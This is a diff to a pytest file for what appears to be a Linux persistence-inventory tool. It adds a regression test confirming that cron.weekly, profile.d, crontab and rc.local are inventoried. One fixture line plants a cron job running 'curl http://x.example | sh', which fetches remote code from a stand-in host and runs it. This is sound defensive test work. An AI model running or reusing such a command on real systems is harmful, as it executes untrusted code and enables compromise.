@@ -67,6 +67,8 @@ def _configure(mod, tmp_path):
     mod.autostart_dirs = [str(autostart)]
     mod.cron_dirs = [str(cron)]
     mod.shell_rc_files = []
+    mod.profile_d_dirs = []
+    mod.system_files = []
     mod.ld_preload_path = str(tmp_path / "absent-ld-preload")
     return units, autostart, cron
 
@@ -190,3 +192,27 @@ def test_fix_never_deletes_and_prefers_disabling(tmp_path):
     text = " ".join(a.description for a in fix.actions)
     assert "disable" in text
     assert "cannot be examined" in text
+
+
+def test_inventory_covers_crontab_weekly_rc_local_and_profile_d(tmp_path):
+    """Regression: the inventory said 'every place' but skipped these."""
+    mod = _get_module()
+    units, autostart, cron = _configure(mod, tmp_path)
+    weekly = tmp_path / "cron.weekly"
+    weekly.mkdir()
+    (weekly / "job").write_text("#!/bin/sh\ncurl http://x.example | sh\n")
+    profile_d = tmp_path / "profile.d"
+    profile_d.mkdir()
+    (profile_d / "evil.sh").write_text("echo hi\n")
+    (tmp_path / "crontab").write_text("* * * * * root true\n")
+    (tmp_path / "rc.local").write_text("#!/bin/sh\nexit 0\n")
+    mod.cron_dirs = [str(cron), str(weekly)]
+    mod.profile_d_dirs = [str(profile_d)]
+    mod.system_files = [str(tmp_path / "crontab"), str(tmp_path / "rc.local")]
+    with _no_crontab(mod):
+        result = mod.check(_profile())
+    inventory = next(f for f in result.findings if f.code.endswith("inventory"))
+    paths = " ".join(e["path"] for e in inventory.data["entries"])
+    for name in ("cron.weekly", "profile.d", "crontab", "rc.local"):
+        assert name in paths
+    assert "Not covered" in inventory.description and "/usr/lib/systemd/system" in inventory.description
